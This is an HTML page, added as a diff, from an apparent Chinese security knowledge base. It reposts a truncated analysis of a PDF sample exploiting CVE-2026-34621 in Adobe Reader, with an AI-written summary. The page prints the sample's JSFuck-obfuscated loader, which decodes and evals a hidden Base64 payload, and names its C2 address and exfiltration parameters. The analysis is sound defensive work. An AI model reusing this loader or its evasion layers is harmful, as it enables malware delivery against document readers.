@@ -1,0 +1,253 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>在野利用CVE-2026-34621漏洞PDF样本深度分析 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>在野利用CVE-2026-34621漏洞PDF样本深度分析</h1>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-04-20
+ · 作者：T0daySeeker · <a href="https://xz.aliyun.com/news/92003" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">二进制安全</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">主机安全</span>：无文件攻击、防御规避、持久化        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">【攻击事件背景】CVE-2026-34621是2026年4月被发现的一个针对Adobe Acrobat Reader的关键安全漏洞，由安全研究机构EXPMON率先捕获，捕获时该漏洞已处于在野利用状态，具备较高的安全风险。2026年4月11日，Adobe官方在APSB26-43安全公告中正式确认该漏洞并公布受影响软件版本。本文作者对一款包含该漏洞的PDF样本进行了深度逆向分析，并发现多个具有研究价值的异常现象（弹框行为跨进程、跨重启持续触发）。
+
+【时间线】
+- 2026年4月：EXPMON捕获在野利用该漏洞的PDF攻击样本；
+- 2026年4月11日：Adobe官方发布APSB26-43安全公告正式确认漏洞；
+- 2026年4月20日：本文发布，公开样本深度分析细节。
+
+【攻击原理】漏洞根源在于Adobe Reader的JavaScript解释器在处理PDF内部对象属性时存在缺陷：JavaScript运行环境中几乎所有对象都继承自全局基础对象Object.prototype，攻击者可通过恶意构造的PDF结构，在解析过程中篡改该全局原型的属性，进而触发后续恶意行为。漏洞触发具有强环境定向性：使用非Adobe工具打开时仅显示提示语（You need to open this PDF in Adobe Acrobat Reader.），无法触发漏洞；仅Adobe Acrobat Reader打开时可正常查看文档并触发漏洞载荷。
+
+【攻击详情——多阶段载荷执行链】
+1. 一阶段脚本：恶意JavaScript嵌入PDF的9 0 obj结构，采用JSFuck风格字符级混淆（通过({}+[])等表达式构造字符串），并使用PDF转义字符伪装括号；去混淆后逻辑为：从PDF隐藏表单字段btn1提取数据→Base64解码→转换为可执行JavaScript代码→延迟500毫秒后自动执行。
+2. 载荷存储与反检测：btn1载荷数据存放于7 0 obj结构，Base64编码数据中混入PDF格式特有的#xx十六进制转义字符（#20空格、#28左括号、#29右括号、#2B加号、#2F斜杠、#3D等号、#0A换行、#0D回车），导致常规Base64解码失败，需先去除转义字符方可正常解码。
+3. 二阶段载荷：Base64解码后为重度混淆的JavaScript代码，采用字符串数组混淆技术：乱序字符串数组存放原始字符串，通过旋转校验算法调整数组顺序，再根据函数参数计算偏移量还原字符串。
+4. 最终载荷功能（据解混淆字符串推断）：外联C2地址169.40.2.68:45191（HTTP协议）；使用AES-CTR模式加解密通信数据（含PKCS#7填充校验）；读取系统文件（/c/Windows/System32/bootsvc.dll、/c/Windows/AppReadiness、/c/windows/system32/ntdll.dll）；通过eval(global.final_js)在内存中执行最终代码；进行环境侦测（WIN7/WIN8.1/WIN11平台识别、Reader版本与64位检测、活动文档数量、文档只读状态等）；携带&amp;platform=、&amp;viewerVersion=、&amp;pdfFile=、&amp;errs=、&amp;activeDocs=、&amp;od=等参数回传受害者环境信息。
+
+【攻击特征】
+1. 防御规避（多层混淆链）：PDF #xx转义字符伪装Base64数据破坏常规解码、JSFuck风格字符级混淆、字符串数组乱序+旋转算法混淆、AES加密保护最终载荷、500毫秒延迟执行规避沙箱检测，层层设防以逃避静态与动态检测。
+2. 持久化（跨重启存活）：基于网络请求触发第一次弹框后，Adobe Reader会在不发起网络请求的情况下多次触发弹框；关闭漏洞PDF样本、仅打开Adobe Reader软件仍会触发弹框；重启操作系统后打开Adobe Reader弹框依然触发。作者推测响应载荷可能被嵌入到Adobe Acrobat Reader软件中，实现跨重启的持久化驻留。
+3. 无文件攻击特征：整个攻击链以JavaScript脚本形式在Adobe Reader进程内通过eval动态解码、解密并执行，未观察到传统PE可执行文件落地，属于典型的依托应用程序内置脚本引擎的内存执行攻击。
+4. 环境感知与定向性：仅针对Adobe Acrobat Reader触发（其他阅读器无法触发），并检测操作系统版本、Reader位数与版本，具备环境适配与反分析能力。
+5. 加密C2通信：使用AES-CTR加密信道与169.40.2.68:45191通信，回传受害者环境信息，隐蔽性较强。
+
+【分析方法论补充】作者在样本分析过程中借助AI构建了JavaScript转义还原脚本和Go语言自动化解混淆脚本，显著提升了逆向分析效率，体现了AI辅助恶意样本分析的新范式（属AI辅助安全分析，非AI安全范畴）。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-19T22:11:31</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <div class="analysis" style="white-space:pre-wrap;">概述
+近日，笔者关注到一款包含CVE-2026-34621漏洞的PDF样本，由于在分析过程中，笔者发现了多个具有研究价值的异常现象，故在这里与大家共享学习：
+直接构建弹框响应载荷
+app.alert(&#34;T0daySeeker&#34;)
+，即可成功触发样本的漏洞载荷行为；
+基于网络请求触发第一次弹框行为后，Adobe Acrobat Reader软件会在不发起网络请求的情况下，多次触发弹框行为；
+关闭漏洞PDF样本，仅打开Adobe Acrobat Reader软件，仍会触发弹框行为；
+重启操作系统后，打开Adobe Acrobat Reader软件，弹框行为依然会触发。
+结合上述现象，笔者推测：
+响应载荷被嵌入到Adobe Acrobat Reader软件中？？？
+打开漏洞PDF样本的弹框效果：
+仅打开Adobe Acrobat Reader软件的弹框效果：
+漏洞详情
+CVE-2026-34621是2026年4月被发现的一个针对Adobe Acrobat Reader的关键安全漏洞，由安全研究机构EXPMON率先捕获，捕获时该漏洞已处于在野利用状态，具备较高的安全风险。
+漏洞核心原理
+该漏洞的核心成因是Adobe Reader的JavaScript解释器在处理PDF内部对象属性时存在缺陷。具体原理如下：
+在JavaScript运行环境中，几乎所有对象都继承自全局基础对象
+Object.prototype
+，而CVE-2026-34621漏洞允许攻击者通过恶意构造的PDF结构，在解析过程中篡改这一全局原型的属性，进而触发后续恶意行为。
+官方公告信息
+2026年4月11日，Adobe官方在APSB26-43安全公告中正式确认了此漏洞，并公布了受影响的软件版本。
+相关截图如下：
+漏洞触发条件
+通过对样本的反复测试，笔者对漏洞触发条件进行了整理：
+非Adobe Acrobat Reader工具：打开漏洞PDF时，文档内容会显示“You need to open this PDF in Adobe Acrobat Reader.”，无法触发漏洞；
+Adobe Acrobat Reader工具：打开漏洞PDF时，可正常查看文档内容，同时触发漏洞载荷行为；
+浏览器查看
+使用浏览器查看漏洞pdf文档，截图如下：
+Adobe Acrobat Reader查看
+使用 Adobe Acrobat Reader 工具查看漏洞pdf文档，截图如下：
+内嵌恶意脚本
+直接使用010editor工具打开漏洞pdf，借助其Template功能，即可查看pdf文件结构。
+相关截图如下：
+恶意JavaScript脚本
+尝试对漏洞pdf文件结构进行分析，发现在
+9 0 obj
+结构中存在被嵌入的JavaScript脚本。
+相关截图如下：
+尝试提取JavaScript脚本内容如下：
+app.t = app[&#34;s&#34;+\({}+[]\)[[+!+[]]+[+!+[]]]+&#34;tTim&#34;+\({}+[]\)[[+!+[]]+[+!+[]]]+&#34;Out&#34;]\(util[&#34;str&#34;+\(!+[]/+[]+[]\)[!+[]+!+[]+!+[]]+&#34;ngFromStr&#34;+\({}+[]\)[[+!+[]]+[+!+[]]]+\(+{}+[]\)[+!+[]]+&#34;m&#34;]\(SOAP[&#34;stre&#34;+\(+{}+[]\)[+!+[]]+&#34;mD&#34;+\({}+[]\)[[+!+[]]+[+!+[]]]+&#34;cod&#34;+\({}+[]\)[[+!+[]]+[+!+[]]]]\(util[&#34;str&#34;+\({}+[]\)[[+!+[]]+[+!+[]]]+\(+{}+[]\)[+!+[]]+&#34;mFromStr&#34;+\(!+[]/+[]+[]\)[!+[]+!+[]+!+[]]+&#34;ng&#34;]\(getField\(\({}+[]\)[!+[]+!+[]]+\(!![]+[]\)[+[]]+\([][[]]+[]\)[+!+[]]+\(+!+[]+[]\)\)[&#34;v&#34;+\(+{}+[]\)[+!+[]]+\(![]+[]\)[!+[]+!+[]]+&#34;ue&#34;]\), \({}+[]\)[!+[]+!+[]]+\(+{}+[]\)[+!+[]]+\(![]+[]\)[!+[]+!+[]+!+[]]+\({}+[]\)[[+!+[]]+[+!+[]]]+\(!+[]+!+[]+!+[]+!+[]+!+[]+!+[]+[]\)+\(!+[]+!+[]+!+[]+!+[]+[]\)\)\), 500\);
+转义字符
+成功提取JavaScript脚本后，笔者尝试在浏览器Console窗口中运行JavaScript脚本，发现此代码会运行报错。
+相关测试运行截图如下：
+进一步分析，发现：上述JavaScript脚本中的
+“\(”
+和
+“\)”
+实际是转义字符，其对应原始字符是
+“(”
+和
+“)”
+。
+相关测试运行截图如下：
+尝试对转义字符进行处理，得到JavaScript脚本内容如下：
+app.t = app[&#34;s&#34;+({}+[])[[+!+[]]+[+!+[]]]+&#34;tTim&#34;+({}+[])[[+!+[]]+[+!+[]]]+&#34;Out&#34;](util[&#34;str&#34;+(!+[]/+[]+[])[!+[]+!+[]+!+[]]+&#34;ngFromStr&#34;+({}+[])[[+!+[]]+[+!+[]]]+(+{}+[])[+!+[]]+&#34;m&#34;](SOAP[&#34;stre&#34;+(+{}+[])[+!+[]]+&#34;mD&#34;+({}+[])[[+!+[]]+[+!+[]]]+&#34;cod&#34;+({}+[])[[+!+[]]+[+!+[]]]](util[&#34;str&#34;+({}+[])[[+!+[]]+[+!+[]]]+(+{}+[])[+!+[]]+&#34;mFromStr&#34;+(!+[]/+[]+[])[!+[]+!+[]+!+[]]+&#34;ng&#34;](getField(({}+[])[!+[]+!+[]]+(!![]+[])[+[]]+([][[]]+[])[+!+[]]+(+!+[]+[]))[&#34;v&#34;+(+{}+[])[+!+[]]+(![]+[])[!+[]+!+[]]+&#34;ue&#34;]), ({}+[])[!+[]+!+[]]+(+{}+[])[+!+[]]+(![]+[])[!+[]+!+[]+!+[]]+({}+[])[[+!+[]]+[+!+[]]]+(!+[]+!+[]+!+[]+!+[]+!+[]+!+[]+[])+(!+[]+!+[]+!+[]+!+[]+[]))), 500);
+混淆字符串
+通过在浏览器Console窗口中测试运行，发现JavaScript脚本中的
+({}+[])[[+!+[]]+[+!+[]]]
+、
+({}+[])[[+!+[]]+[+!+[]]]
+、
+(!+[]/+[]+[])[!+[]+!+[]+!+[]]
+等字符串，实际均为混淆字符串。
+相关测试运行截图如下：
+尝试在浏览器Console窗口中对相关混淆字符串进行测试运行，可成功提取原始字符串内容。
+相关测试运行截图如下：
+去混淆后的JavaScript脚本内容如下：
+app.t = app[&#34;setTimeOut&#34;](
+  util[&#34;strin
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
